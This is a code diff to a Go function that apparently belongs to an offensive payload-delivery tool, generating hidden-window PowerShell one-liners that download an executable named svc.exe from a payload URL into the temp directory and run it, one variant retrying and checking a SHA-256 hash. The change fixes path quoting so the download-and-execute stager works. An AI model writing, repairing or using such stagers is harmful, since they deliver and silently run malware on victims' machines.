@@ -287,8 +287,16 @@ func buildOneLinersWithObfuscation(payloadType, ps1Code, payloadURL, hostPath, p
 		items = append(items, oneLinerItem{
 			Name: "PowerShell Download + Exec",
 			Desc: "Download EXE to temp dir and execute",
+			// $env:TEMP must NOT sit inside the single quotes: PowerShell does not
+			// expand variables in a single-quoted literal, so the old form wrote a
+			// file literally named "$env:TEMP\\svc.exe" in the current directory
+			// (and Start-Process then failed: the file it looked for did not
+			// exist). The path is built with Join-Path instead. Double backslashes
+			// are also gone: inside a double-quoted -c string PowerShell treats
+			// "\\" as a literal two-character escape only for cmd.exe, so the
+			// payload path must be a plain single backslash.
 			Command: fmt.Sprintf(
-				`powershell -nop -w hidden -c "$p='$env:TEMP\\svc.exe';[Net.WebClient]::new().DownloadFile('%s',$p);Start-Process $p"`,
+				`powershell -nop -w hidden -c "$p=Join-Path $env:TEMP 'svc.exe';[Net.WebClient]::new().DownloadFile('%s',$p);Start-Process $p"`,
 				payloadURL),
 		})
 		items = append(items, oneLinerItem{
@@ -331,7 +339,7 @@ func buildOneLinersWithObfuscation(payloadType, ps1Code, payloadURL, hostPath, p
 				Name: "PowerShell Download + Verify (SHA256 + retry)",
 				Desc: "Download with retries, verify SHA-256, execute only on match",
 				Command: fmt.Sprintf(
-					`powershell -nop -w hidden -c "$u='%s';$p='$env:TEMP\svc.exe';$h='%s';for($i=0;$i -lt 3;$i++){$o=0;try{& curl.exe -sL -C - $u -o $p}catch{};try{$o=(Get-FileHash $p -Algorithm SHA256).Hash}catch{};if($o -eq $h){Start-Process $p;break};Start-Sleep 3}"`,
+					`powershell -nop -w hidden -c "$u='%s';$p=Join-Path $env:TEMP 'svc.exe';$h='%s';for($i=0;$i -lt 3;$i++){$o=0;try{& curl.exe -sL -C - $u -o $p}catch{};try{$o=(Get-FileHash $p -Algorithm SHA256).Hash}catch{};if($o -eq $h){Start-Process $p;break};Start-Sleep 3}"`,
 					payloadURL, sha256hex),
 			})
 			items = append(items, oneLinerItem{
